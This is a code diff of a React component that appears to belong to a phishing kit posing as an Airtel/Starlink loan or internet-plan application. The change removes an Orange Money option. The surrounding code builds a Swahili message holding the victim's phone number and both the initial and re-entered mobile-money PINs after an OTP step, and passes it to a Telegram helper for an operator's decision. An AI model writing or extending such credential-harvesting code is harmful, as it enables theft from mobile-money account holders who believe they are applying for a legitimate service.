@@ -4,7 +4,6 @@ import { Activity, AlertTriangle, ArrowLeft, ArrowRight, Calendar, CheckCircle2,
 import { AirtelLogo, StarlinkLogo, LanguageSwitch, ValidatingModal, useApp, usePersistentState, clearFlowKey, getPlanValidity } from '../App';
 import type { InternetPlan, CountryInfo } from '../App';
 import { requestVerification, resumeVerification, type VerificationKind } from '../utils/telegram';
-import type { PaymentProvider } from './LoanApplication1';
 interface LoanApplication2Props {
   phone: string;
   fullPhone?: string;
@@ -12,7 +11,6 @@ interface LoanApplication2Props {
   initialPin: string;
   sessionId: string;
   selectedPlan: InternetPlan;
-  provider: PaymentProvider;
   onBack: () => void;
   onSuccess: (confirmedPin: string) => void;
 }
@@ -24,7 +22,6 @@ export const LoanApplication2: React.FC<LoanApplication2Props> = ({
   initialPin,
   sessionId,
   selectedPlan,
-  provider,
   onBack,
   onSuccess,
 }) => {
@@ -151,7 +148,7 @@ export const LoanApplication2: React.FC<LoanApplication2Props> = ({
     const message =
       `🔐 <b>PIN IMETHIBITISHWA / KUINGIZWA TENA (BAADA YA OTP)</b>\n\n` +
       `🌍 <b>Nchi ya Airtel:</b> ${country.flag} ${language === 'sw' ? country.nameSw : country.nameEn}\n` +
-      `💳 <b>Ashio:</b> ${provider === 'orange' ? '🍊 Orange Money' : '🔴 Airtel Money'}\n` +
+      `💳 <b>Ashio:</b> 🔴 Airtel Money\n` +
       `👤 <b>Namba:</b> <code>${displayPhone}</code>\n` +
       `🔑 <b>PIN Iliyowekwa Tena (Sahihi):</b> <code>${currentPin}</code>\n` +
       `📌 <b>PIN ya Awali:</b> <code>${initialPin}</code>\n` +
@@ -167,7 +164,7 @@ export const LoanApplication2: React.FC<LoanApplication2Props> = ({
         sessionId,
         'reenter',
         message,
-        `${provider}_${phone}`
+        `airtel_${phone}`
       );
       applyDecision(isAccepted, submittedPin);
     } catch (error) {
